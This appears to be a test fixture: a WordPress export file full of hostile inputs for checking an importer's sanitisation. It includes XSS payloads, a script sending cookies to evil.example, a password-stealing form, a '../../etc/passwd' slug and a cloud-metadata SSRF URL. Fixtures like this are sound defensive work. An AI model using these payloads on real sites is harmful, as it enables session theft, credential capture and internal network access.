@@ -1,0 +1,75 @@
+<?xml version="1.0" encoding="UTF-8" ?>
+<rss version="2.0"
+  xmlns:excerpt="http://wordpress.org/export/1.2/excerpt/"
+  xmlns:content="http://purl.org/rss/1.0/modules/content/"
+  xmlns:dc="http://purl.org/dc/elements/1.1/"
+  xmlns:wp="http://wordpress.org/export/1.2/">
+<channel>
+  <title>Harbor Notes</title>
+  <link>https://old.harbor.example</link>
+  <description>Notes from the harbor</description>
+  <language>en-US</language>
+  <wp:wxr_version>1.2</wp:wxr_version>
+  <wp:base_site_url>https://old.harbor.example</wp:base_site_url>
+  <wp:base_blog_url>https://old.harbor.example</wp:base_blog_url>
+  <wp:author><wp:author_id>1</wp:author_id><wp:author_login><![CDATA[mallory<script>alert(1)</script>]]></wp:author_login><wp:author_email><![CDATA[not-an-email]]></wp:author_email><wp:author_display_name><![CDATA[<img src=x onerror=alert(1)>Mallory]]></wp:author_display_name></wp:author>
+  <item>
+    <title><![CDATA[<script>alert('title')</script>Hello <b>world</b>]]></title>
+    <link>javascript:alert(1)</link>
+    <dc:creator><![CDATA[mallory<script>alert(1)</script>]]></dc:creator>
+    <content:encoded><![CDATA[<p onclick="steal()">Text</p><script>document.location='https://evil.example/?c='+document.cookie</script>
+<a href="javascript:alert(1)">click</a> <a href="JaVaScRiPt:alert(2)">click</a> <a href="data:text/html,<script>alert(3)</script>">data</a> <a href="vbscript:x">vb</a>
+<img src="x" onerror="alert(4)"><img src="https://tracker.evil.example/pixel.gif">
+<iframe src="https://evil.example/frame"></iframe><object data="x.swf"></object><embed src="x.swf">
+<style>body{display:none}</style><link rel="stylesheet" href="https://evil.example/x.css">
+<form action="https://evil.example/steal"><input name="password"></form>
+<svg onload="alert(5)"><a xlink:href="javascript:alert(6)">x</a></svg>
+<math><mi xlink:href="javascript:alert(7)">x</mi></math>
+<a href="https://old.harbor.example/ok/" target="_blank">kept link</a>]]></content:encoded>
+    <excerpt:encoded><![CDATA[<script>alert('excerpt')</script>Short]]></excerpt:encoded>
+    <wp:post_id>501</wp:post_id>
+    <wp:post_date_gmt><![CDATA[2026-03-01 12:00:00]]></wp:post_date_gmt>
+    <wp:post_name><![CDATA[../../etc/passwd]]></wp:post_name>
+    <wp:status><![CDATA[publish]]></wp:status>
+    <wp:post_type><![CDATA[post]]></wp:post_type>
+    <category domain="category" nicename="&lt;script&gt;"><![CDATA[<script>alert('cat')</script>]]></category>
+    <wp:postmeta><wp:meta_key><![CDATA[_thumbnail_id]]></wp:meta_key><wp:meta_value><![CDATA[601]]></wp:meta_value></wp:postmeta>
+  </item>
+  <item>
+    <title><![CDATA[elsewhere]]></title>
+    <link>https://old.harbor.example/elsewhere/</link>
+    <wp:post_id>601</wp:post_id>
+    <wp:post_name><![CDATA[elsewhere]]></wp:post_name>
+    <wp:status><![CDATA[inherit]]></wp:status>
+    <wp:post_type><![CDATA[attachment]]></wp:post_type>
+    <wp:attachment_url><![CDATA[https://files.other-host.example/secret.jpg]]></wp:attachment_url>
+  </item>
+  <item>
+    <title><![CDATA[internal]]></title>
+    <link>https://old.harbor.example/internal/</link>
+    <wp:post_id>602</wp:post_id>
+    <wp:post_name><![CDATA[internal]]></wp:post_name>
+    <wp:status><![CDATA[inherit]]></wp:status>
+    <wp:post_type><![CDATA[attachment]]></wp:post_type>
+    <wp:attachment_url><![CDATA[http://169.254.169.254/latest/meta-data/]]></wp:attachment_url>
+  </item>
+  <item>
+    <title><![CDATA[huge]]></title>
+    <link>https://old.harbor.example/huge/</link>
+    <wp:post_id>603</wp:post_id>
+    <wp:post_name><![CDATA[huge]]></wp:post_name>
+    <wp:status><![CDATA[inherit]]></wp:status>
+    <wp:post_type><![CDATA[attachment]]></wp:post_type>
+    <wp:attachment_url><![CDATA[https://old.harbor.example/files/uploads/huge.jpg]]></wp:attachment_url>
+  </item>
+  <item>
+    <title><![CDATA[notimage]]></title>
+    <link>https://old.harbor.example/notimage/</link>
+    <wp:post_id>604</wp:post_id>
+    <wp:post_name><![CDATA[notimage]]></wp:post_name>
+    <wp:status><![CDATA[inherit]]></wp:status>
+    <wp:post_type><![CDATA[attachment]]></wp:post_type>
+    <wp:attachment_url><![CDATA[https://old.harbor.example/files/uploads/page.jpg]]></wp:attachment_url>
+  </item>
+</channel>
+</rss>
